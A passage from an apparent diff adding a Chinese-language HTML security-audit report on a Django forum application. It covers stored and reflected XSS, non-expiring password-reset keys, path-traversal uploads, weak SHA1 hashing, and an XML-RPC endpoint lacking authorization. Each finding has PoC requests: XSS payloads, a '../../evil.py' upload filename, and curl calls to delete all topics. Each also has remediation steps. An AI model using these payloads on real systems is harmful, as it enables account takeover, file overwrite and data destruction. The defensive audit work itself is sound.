+          <div class="detail"><strong>Verification:</strong> [离线代码审查（逐行核对 MIDDLEWARE_CLASSES 与 URL 路由定义）+ 全库 search csrf 交叉验证] 确认：1) settings.py:98-104 MIDDLEWARE_CLASSES 仅 3 项，无 CsrfViewMiddleware/无 XFrameOptionsMiddleware；2) search 'csrf' 全库仅 4 命中（django_xmlrpc/views.py:50,52,73 与 templates/wiki/ajax_add_topic.html:56），无任何 middleware 注册；3) wiki/urls.py:34-38 五种 manage_topic 状态变更均为无方法限制的 URL；4) admin/urls.py:50-52 reboot/update_bbs 为无方法限制 GET 路由。未做跨站浏览器实测（无浏览器工具），故为 partially_verified。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具，未做跨站浏览器实测；本条为代码审查确认。" alt="无截图：纯代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具，未做跨站浏览器实测；本条为代码审查确认。</p>'"><p>无截图：纯代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 在 settings.py 的 MIDDLEWARE_CLASSES 中恢复 `django.middleware.csrf.CsrfViewMiddleware`（Django 1.2 为 `django.contrib.csrf.middleware.CsrfMiddleware`），并在所有 POST 表单中加 `{% csrf_token %}`；2) 将所有状态变更路由（admin 四类 del、wiki manage_topic/del_post/remove_attachment/reboot/push_news/email2all/update_bbs）改为仅限 POST（用 @require_POST 或视图内校验 request.method），拒绝 GET；3) 删改操作改为带表单确认页的 POST，并加同源 Referer/Origin 校验。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-007</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.6)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>普通发帖 markup 硬编码为 none 且未启用 safe_mode，经 |safe 输出导致存储型 XSS</h3>
+          <p class="summary">Post.save() 根据 markup 分流渲染，其中唯一启用 safe_mode='escape' 的是 markdown 分支；而普通发帖与回复的 markup 都被服务端硬编码为 'none'（ydata/forms.py:46 的 AddPostForm.save 与 wiki/views.py:435 的 replayAJAX）。'none' 分支调用 Markdown(extensions=['fenced_code']).convert(...) 时未传 safe_mode，而 lib/markdown/__init__.py:188 的默认值为 safe_mode=False，因此原始 HTML 被保留。随后 body_html 以 {{ post.body_html|safe }} 直接输出（wiki/utils.py:18、templates/wiki/replayAJAX.html:16、templates/wiki/topic.html 等共 8 处）。综上，任何登录用户只要发一个包含 <script> 的帖子即可对所有浏览该帖的用户实施存储型 XSS。同类问题：Topic.save_file() 的 convertFile 同样未传 safe_mode；ylinux_text_filter 又把 Attachment.name / Topic.name 未转义拼进 HTML。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.6/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意注册用户发帖/回复即可以存储型 XSS 在任意浏览者的浏览器中执行任意脚本（包括管理员）；结合会话 cookie 未设 HttpOnly（sessions/middleware.py:37-41）可直接窃取会话、接管账号；也可代替管理员调用 /admin/ 下的所有后台接口（群发邮件、删目录、重启进程等）。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（需任意一个注册账号）
+
+1. 发一个帖子或回复，body 填：
+```html
+<script>alert(document.cookie)</script>
+```
+具体请求（回复到某 topic）：
+```http
+POST /wiki/topic/<topicID>/replayAJAX/ HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Cookie: sessionid=<普通用户会话>
+
+body=<script>alert(document.cookie)</script>
+```
+或直接开新主题：
+```http
+POST /wiki/catalog/<catalogID>/addtopic/  （表单类 AddPostForm）
+```
+
+2. 预期：服务端将 markup 硬编码为 'none'，Post.save() 走 `Markdown(extensions=['fenced_code']).convert(...)`（未传 safe_mode，默认 False），原始 HTML 被原样保留进 body_html。
+
+3. 任何用户（含管理员）打开该主题页（GET /wiki/topic/<topicID>/），经 wiki/utils.py:18 或 templates/wiki/replayAJAX.html:16 的 `{{ post.body_html|safe }}` 直接输出，脚本即执行。
+
+四、持久化与放大：帖子内容存下后永久生效，无需再发请求。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查（逐行核实 markup 赋值、Markdown 默认 safe_mode 与 |safe 输出）；未做动态发帖验证（需登录且属写操作）] 确认：1) ydata/forms.py:46 与 wiki/views.py:435 均硬编码 markup='none'；2) ydata/models.py:260 的 none 分支未传 safe_mode；3) lib/markdown/__init__.py:188 默认 safe_mode=False；4) search 'safe_mode' 只在 ydata/models.py:256 的 markdown 分支传入 escape；5) wiki/utils.py:18 与 templates/wiki/replayAJAX.html:16 存在 {{ post.body_html|safe }}；6) 未建测试帖进行浏览器实测，故为 partially_verified。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具且未登录发帖，无法截图；本条为代码审查确认。" alt="无截图：纯代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具且未登录发帖，无法截图；本条为代码审查确认。</p>'"><p>无截图：纯代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 所有用户内容的渲染路径均启用 safe_mode（Post.save 的 none 分支改为 Markdown(..., safe_mode='escape')，Topic.save_file 的 convertFile 也传入 safe_mode）；2) 更彻底的做法是用白名单 HTML 清洗器（如 bleach）对 body_html 做 sanitize 后再存库，而不要依赖 markdown 的 safe_mode；3) ylinux_text_filter 中拼接： a.name / t.name / img.name 必须先 escape；4) 模板层尽量去掉 |safe，或先用 bleach 清洗；5) 会话 cookie 加 HttpOnly。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="authentication" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-008</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>密码重置链接永不过期且可重复使用，activation_key 改密后不失效</h3>
+          <p class="summary">密码重置视图仅凭 URL 中的 key 查 `Register.objects.get(activation_key=key)`，命中后直接取该 email 对应的 User 并呈现 SetPasswordForm，提交即可设新密码。该 key 由 `reset_activation_key()` 用 5 位弱随机盐生成（sha1(salt+email)），但完全没有时间戳、没有过期、没有一次性标记：改密成功后 activation_key 不变，链接可无限次重放（包括受害者自己改密后）。项目里虽已存在带过期/一次性校验的 tokens.PasswordResetTokenGenerator，但只被从未实例化的 PasswordResetForm 引用，整体为死代码（settings.py 也因此从未定义它依赖的 PASSWORD_RESET_TIMEOUT_DAYS）。同视图还把查不到的 key 直接 %s 拼进 HttpResponseForbidden（已在另一条报告为反射型 XSS）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 重置密钥永不过期、可重复使用、也不因密码变更而失效：任何一次泄露的重置链接（历史邮件、浏览器记录、日志、邮件泄露）都可以无限次重放，永久控制目标账号。即使受害者已自行改密，旧链接依然有效。同时该路径没有口令长度与复杂度校验（SetPasswordForm 仅比对两次输入是否相等），新口令可能极弱。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现
+
+1. 引导目标用户提交重置申请（POST /account/password/reset/ 体为 email=<目标邮箱>），服务端生成/复用 `Register.activation_key` 并发送链接：
+`http://ylinux.org/account/password/reset/<activation_key>`
+
+2. 攻击者拿到该 key（日志/邮件/Referer/历史记录），即可反复访问：
+```http
+GET /account/password/reset/<activation_key>/ HTTP/1.1
+```
+页面正常渲染 SetPasswordForm（证明 key 有效，不校验是否已用过）。
+
+3. 提交新口令：
+```http
+POST /account/password/reset/<activation_key>/ HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+
+new_password1=attacker123&new_password2=attacker123
+```
+
+4. 关键：`SetPasswordForm.save()`（forms.py:166-170）只调用 `user.set_password(...)`，**从不修改或清除 `Register.activation_key`**，tokens.py 中带过期校验的 default_token_generator 也从未被调用。因此：
+   - 重置后该链接仍然有效，可再次改密（无时间限制、无一次性标记）；
+   - 受害者自己改密后也无法使该链接失效。
+
+5. 检查点：对同一 key 重复步骤 2-3 两次，预期两次都成功。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查 + search 交叉验证 + http_probe 否定哨兵枚举路径；未做真实改密（属写操作且需控制注册邮箱）] 确认：1) views.py:206 仅以 activation_key 查 Register，无 updated 时间比对也无一次性标记；2) forms.py:166-170 SetPasswordForm.save() 只调 set_password，从不轮换 activation_key（对比 models.py:383 注册路径会写 ACTIVATED 哨兵，重置路径没有）；3) tokens.py:37 的过期校验存在于从未被调用的代码路径（search 仅命中 forms.py:8 与 :120 的默认参数）；4) settings.py 全文无 PASSWORD_RESET_TIMEOUT_DAYS；5) 本实例不存在对应哨兵的已激活用户：GET /account/password/reset/ALREADY_ACTIVATED/ 返回 403『错误的 Key ： ALREADY_ACTIVATED』，故哨兵枚举不可行。未执行改密重放实测。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具，且完成一次性重放需控制注册邮箱；本条以代码审查 + http_probe 否定哨兵路径为依据。" alt="无截图：代码审查结论（http_probe 已否定 ALREADY_ACTIVATED 哨兵路径）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具，且完成一次性重放需控制注册邮箱；本条以代码审查 + http_probe 否定哨兵路径为依据。</p>'"><p>无截图：代码审查结论（http_probe 已否定 ALREADY_ACTIVATED 哨兵路径）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 改用已存在的 app/account/tokens.py 中的 PasswordResetTokenGenerator（它基于 user.password + last_login + 时间戳，天然一次性且带过期），并在 settings.py 补上 `PASSWORD_RESET_TIMEOUT_DAYS = 3`；2) 若仍用 activation_key 方式，则在 password_reset 视图改密成功后必须立即轮换/清除 `register.activation_key`（再次调用 reset_activation_key 或删除该行）；3) 为 Register.activation_key 加 unique 索引，避免碰撞；4) SetPasswordForm 增加口令长度与复杂度校验。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="file_handling" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-009</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.9)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">file_handling</span>
+          </div>
+          <h3>附件上传直接用上传原始文件名拼路径无净化，可路径穿越任意文件写</h3>
+          <p class="summary">ydata.upload_single_file 把客户端上传的原始文件名 f.name 直接拼进保存路径：`local_name = str(id) + '-' + str(req.user.id) + '-' + f.name`，再用 os.path.join(MEDIA_ROOT, ATTACHMENT_UPLOAD_TO, local_name) 拼出完整路径并 open(save_path, 'wb+') 写入。全程没有任何 basename 取净化、没有路径分隔符过滤、也没有 realpath 前缀校验，因此文件名中包含 `../` 即可目录穿越，把文件写到 MEDIA_ROOT 之外。后续 Attachment.path 存的就是这个带穿越序列的 local_name，且 get_absolute_path() 同样直接 os.path.join 拼接，下载时再次受影响。此外该视图未校验 topic.catalog.has_access(req.user)，可把附件挂到无权目录的主题上。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.9/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何登录用户可把文件写到 MEDIA_ROOT/ydata/attachments/ 之外的任意路径（如覆盖项目根下的 settings.py、ylinux.fcgi 等），可导致配置篡改或代码注入（若写到可执行/被引入路径则可升至 RCE）；同时可向其它目录写入任意内容（如向静态目录写 .html 做存储型 XSS、或覆盖 .htaccess 改写规则）。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（需任意登录账号）
+
+1. 构造一个恶意文件名含穿越序列的 multipart 上传：
+```http
+POST /ydata/uploadsf/1/ HTTP/1.1
+Content-Type: multipart/form-data; boundary=X
+Cookie: sessionid=<普通用户会话>
+
+--X
+Content-Disposition: form-data; name="single_file"; filename="../../evil.py"
+Content-Type: application/octet-stream
+
+<写入内容>
+--X--
+```
+
+2. 服务端（ydata/views.py:78-84）：
+`local_name = str(id) + '-' + str(user.id) + '-' + f.name` → `1-5-../../evil.py`
+`save_path = os.path.join(MEDIA_ROOT, 'ydata/attachments', local_name)`
+→ 经 os.path.join 归一后落到 MEDIA_ROOT/ydata/attachments 的上一级，即 `MEDIA_ROOT/ydata/1-5-../../evil.py`；多层 `../` 可直接写出 MEDIA_ROOT（如 `../../../../tmp/pwn`）。
+
+3. 关键：全程既无 os.path.basename，也无文件名白名单、扩展名检查或 realpath 前缀校验；仅 @login_required（：31）。
+
+4. 可重复验证：上传后从返回的 script 片段里的 attachment.id 访问 /ydata/attachment/<id>/download/ 观察。
+注意：目标目录必须存在（MEDIA_ROOT/ydata/attachments 由上传时隐式依赖），否则 open 报错。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查（逐行核对文件名到 save_path 的数据流）；未做真实 multipart 上传（属写操作）] 确认：1) ydata/views.py:78 `local_name = str(id) + '-' + str(req.user.id) + '-' + f.name`，无 basename；2) :79-81 os.path.join(MEDIA_ROOT, ATTACHMENT_UPLOAD_TO, local_name)；3) :82-84 open(save_path,'wb+') 直接写入；4) 全函数仅 @login_required，无文件名白名单/扩展名检查/realpath 校验；5) models.py:373-375 get_absolute_path 同样直接拼接 self.path，下载时二次受影响。未上传实测穿越，故为 partially_verified。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具，且 multipart 上传为写操作；本条为代码审查确认。" alt="无截图：纯代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具，且 multipart 上传为写操作；本条为代码审查确认。</p>'"><p>无截图：纯代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 绝不要用上传原始文件名拼路径：改为服务端生成的随机名（如 uuid4().hex + 白名单扩展名），或至少先取 `os.path.basename(f.name)` 并用黑名单剔除 `..`、`/`、`\`；2) 写入前用 `os.path.realpath(save_path).startswith(os.path.realpath(upload_dir))` 做二次前缀校验；3) 加扩展名/ MIME 白名单；4) 附件存储目录应不在 Web 可访问路径下，并禁止在该目录执行任何脚本；5) 同时在 upload_single_file 中校验 attachment.topic.catalog.has_access(req.user)。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="crypto" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-010</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">crypto</span>
+          </div>
+          <h3>口令散列使用无迭代 SHA1 + 5 位非密码学随机盐，且无口令强度下限</h3>
+          <p class="summary">自研口令散列（account/models.py:228-250）存在多重削弱：1) fixed algo='sha1'，完全无迭代（一轮 SHA1）；2) 盐只有 5 位十六进制（≈2^20 空间），且盐用 random.random()（非密码学随机）生成；3) check_password 用 `hsh == get_hexdigest(...)` 做非常量时间比较，存在计时泄露；4) 对老格式（无 $ 分隔）仍允许无盐 md5 校验，且在认证路径上顺带 set_password+save（写库副作用）；5) SetPasswordForm/RegisterForm 没有任何口令长度与复杂度下限（仅比对两次输入是否相等）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 数据库一旦泄露（本仓库还硬编码了 DB 凭据与 SECRET_KEY），所有用户口令可被 GPU 快速批量破解（SHA1 无迭代 + 5 位十六进制盐几乎无防护）；且盐由非密码学随机的 random.random() 生成，同种子可预测。同时没有任何口令复杂度/长度下限，用户可能设 1 位口令。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（离线）
+
+1. 从 User 表取一条 password 字段，格式为 `sha1$<5位hex>$<sha1hex>`。
+2. 本地验证该盐只提供 ≈2^20 空间、无 key stretching：
+```python
+import hashlib
+salt = 'ab12c'            # 取自 DB 的 5 位
+hsh  = hashlib.sha1(salt + candidate).hexdigest()   # 单次 SHA1 即可比对
+assert hsh == db_hash
+```
+3. 可估算破解速度：无迭代的单轮 SHA-1 在单个 GPU 上可达数十亿 hash/s，对弱口令字典瞬间命中；即使不知道盐，也能从目标 hash 中直接读出盐（明存）。
+
+4. 另可看到：口令强度无任何校验，可直接在重置/注册页提交：
+```http
+POST /account/password/reset/<key>/
+
+new_password1=a&new_password2=a
+```
+预期：SetPasswordForm 只比对两次输入是否一致（forms.py:158-164），`a` 这样的口令可被接受。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [离线代码审查] 确认：1) models.py:232 盐为 get_hexdigest(...)[5] 即 5 位 hex，且两个参数均为 random.random()；2) models.py:233 仅单次 get_hexdigest 无迭代；3) models.py:76 用 `==` 比较摘要；4) models.py:243-248 老格式分支用无盐 md5 且在认证路径 save() 写库；5) forms.py:158-164 SetPasswordForm.clean_new_password2 仅比对两次输入是否一致，无长度/复杂度校验。未做离线破解实测。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无截图工具；本条为离线密码学实现审查，无需运行截图。" alt="无截图：离线代码审查结论" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无截图工具；本条为离线密码学实现审查，无需运行截图。</p>'"><p>无截图：离线代码审查结论</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 改用带迭代的标准口令散列（PBKDF2-HMAC-SHA256、bcrypt 或 argon2），如不能引入依赖，至少做数千轮 SHA1 迭代并加大盐空间；2) 盐必须用密码学随机数（os.urandom）。当前用 random.random() 生成盐与激活码；3) 改用 hmac.compare_digest 做常量时间比较，避免计时攻击；4) SetPasswordForm / RegisterForm 增加口令长度下限（至少 8-12）与复杂度校验；5) 移除旧 md5 兼容分支（或至少不在此分支自动 set_password+save，避免认证路径写库）。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-011</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.9)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>XML-RPC 接口仅校验认证不校验权限，任意普通用户可清空全站主题/改任意帖</h3>
+          <p class="summary">XML-RPC 接口（/xmlrpc/，settings.py:164-175 注册 8 个方法）全部只用 has_auth(user, passwd) 做身份认证，而 has_auth 仅调用 authenticate() 返回布尔值，完全不做任何权限或对象所有权校验。因此任意一个普通注册用户（甚至未激活账号，因为 ModelBackend.authenticate 不检查 is_active）就可以调用 delete_all_topic 清空全站主题、delete_topic 删除任意主题、edit_topic 修改任意主题的标题与正文（未查 topic.user）、new_topic 向任意目录发帖（Catalog.objects.get(name=ca) 白名单）。另外 XMLRPC_DEBUG=True 使 django_xmlrpc/views.py:82-83 print request.raw_post_data，把含用户名/口令的 XML 请求体写入服务端日志。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.9/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何拥有一个普通账号的人都能通过 XML-RPC 清空全站主题（delete_all_topic）、篡改任意主题标题与正文（edit_topic）、向任意目录发新主题（new_topic）；也可枚举全站目录与最近主题。同时 XMLRPC_DEBUG=True 会把含用户名/口令的原始请求体与响应 print 到服务端日志。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（需一个任意普通账号）
+
+1. 先用 XML-RPC 系统方法确认接口存在：
+```bash
+curl -s http://<target>/xmlrpc/ | head -50
+# 已实测：GET /xmlrpc/ 返回 200，页面标题为 XML-RPC Service并列出方法签名
+```
+
+2. 以普通用户调用 delete_all_topic（仅 has_auth，不校验权限）：
+```bash
+curl -s -X POST http://<target>/xmlrpc/ \
+  -H 'Content-Type: text/xml' \
+  --data '<?xml version="1.0"?>
+<methodCall><methodName>delete_all_topic</methodName>
+<params><param><value>normaluser</value></param>
+<param><value>USERPASS</value></param></params></methodCall>'
+```
+预期：返回 `<boolean>1</boolean>`，全站 Topic 被删。
+
+3. 任意篡改他人主题：
+```xml
+<methodCall><methodName>metaWeblog.editPost</methodName>
+<params><param><value>1</value></param>
+<param><value>normaluser</value></param><param><value>USERPASS</value></param>
+<param><value><struct><member><name>title</name><value>hacked</value></member>
+<member><name>description</name><value>pwned</value></member></struct></value></param>
+<param><value>1</value></param></params></methodCall>
+```
+（方法名映射见 settings.py:164-175：metaWeblog.editPost -> ylinux_xmlrpc.edit_topic）</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查 + http_probe 确认端点可达；未发 POST XML-RPC 实际调用（写操作，且需合法账号口令）] 确认：1) http_probe GET /xmlrpc/ 返回 200，页面标题 'XML-RPC Service'（确认端点开放且列出方法）；2) ylinux_xmlrpc.py:39-45 has_auth 仅调 authenticate() 返回布尔；3) :60-69 delete_all_topic 直接 Topic.objects.all().delete()；4) :168-185 edit_topic 直接 Topic.objects.get(pk=postid) 无所有权校验；5) settings.py:164-175 注册了 8 个方法（含 delete_all_topic）；6) XMLRPC_DEBUG=True 且 django_xmlrpc/views.py:82-83 会 print 请求体。未完成带凭据的 POST 实际验证。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具，且实际调用需普通账号口令；本条以代码审查 + http_probe 认证端点可达为证。" alt="无截图：代码审查 + http_probe 确认 /xmlrpc/ 可达" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具，且实际调用需普通账号口令；本条以代码审查 + http_probe 认证端点可达为证。</p>'"><p>无截图：代码审查 + http_probe 确认 /xmlrpc/ 可达</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 在所有写方法（delete_topic、delete_all_topic、edit_topic、new_topic、new_media）中增加明确的权限校验：`user.has_perm('ydata.delete_topic')` 等，并校验 topic.user == 用户 或 topic.catalog.has_access(user)；2) delete_all_topic 这种极其危险的方法建议直接移除或仅限 superuser；3) 将 XMLRPC_DEBUG 置为 False（否则含口令的请求体被写入日志）；4) 对 XML-RPC 访问加频率限制与来源 IP 审计。</div>
+        </div>
+        <div class="card" data-severity="critical" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-012</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.3)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>ylab 三个端点完全无鉴权：/lab/update_post_profile 匿名重写全表，/lab/uploadsf 反射型 XSS</h3>
+          <p class="summary">ylab 应用三个视图（time、upload_single_file、update_post_profile）均未加任何鉴权装饰器（ylab/urls.py:5-9 路由，无 @login_required / @permission_required）。其中 update_post_profile 会遍历全表 Post.objects.all() 并逐个 p.save()（每次 save 还会走 Post.save() 重算 body_html），匿名者反复请求即可拖慢/打满；upload_single_file 把客户端可控的 attachment.name 未转义地 %s 拼进 <script> 块返回（无鉴权反射型 XSS）；time 直接把 datetime 对象用 repr 拼进响应。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 匿名者一个请求即可重写全站 Post 的 touser/updated（破坏“回复对象”与排序语义），而每次 p.save() 都会重算 body_html 并触发关联写入，可被反复刷成 DoS；同时 /lab/uploadsf 无鉴权，可把任意文件名（含 <script>）注入 <script> 块返回值，构成无鉴权反射型 XSS。</div>
+          <div class="detail"><strong>PoC:</strong><pre>### 复现（完全无需登录）
+
+```bash
+# 1. 无鉴权反射型 XSS（ylab.upload_single_file）
+curl -s -X POST http://<target>/lab/uploadsf \
+  -F 'f=@/etc/hostname;filename=<script>alert(1)</script>'
+# 响应含：<script>window.parent.AfterSubmit(<span>...<script>alert(1)</script>...</span>);</script>
+# attachment.name 未转义直接拼进 <script> 块
+
+# 2. 无鉴权全表写库（ylab.update_post_profile）
+curl -s http://<target>/lab/update_post_profile
+# 预期返回：更新 posts 完成!（每次请求都会遍历 Post.objects.all() 并 p.save()）
+
+# 3. 无鉴权探测（已实测）
+curl -s http://<target>/lab/time
+# 实测返回：datetime.datetime(...)<script>...parent.createUploadForm()...</script>
+```</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查 + http_probe 实测 /lab/time 匿名可达] 确认：1) http_probe GET /lab/time 返回 200，响应体为 `datetime.datetime(2026, 12, 30, 23, 23, 58, 266339)<script type="text/javascript">parent.ajax_callback(0);parent.createUploadForm()</script>`——证明 /lab/ 前缀路由未加任何鉴权，且 ylab/urls.py 三个路由同一前缀同一视图模块均无装饰器；2) ylab/views.py:37-48 update_post_profile 无任何装饰器且遍历 Post.objects.all() 逐个 save()；3) :32-33 attachment.name 未转义拼入 <script>。未对 /lab/update_post_profile 发 GET（http_probe 状态变更保护规则已拒绝探测）。</div>
+          <div class="screenshot"><img src="未提供（诚实声明）：本环境无浏览器/截图工具；动态证据以 http_probe 实测 /lab/time 响应体代替。" alt="无截图：以 http_probe 实测 /lab/time 匿名 200 响应作为证据" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: 未提供（诚实声明）：本环境无浏览器/截图工具；动态证据以 http_probe 实测 /lab/time 响应体代替。</p>'"><p>无截图：以 http_probe 实测 /lab/time 匿名 200 响应作为证据</p></div>
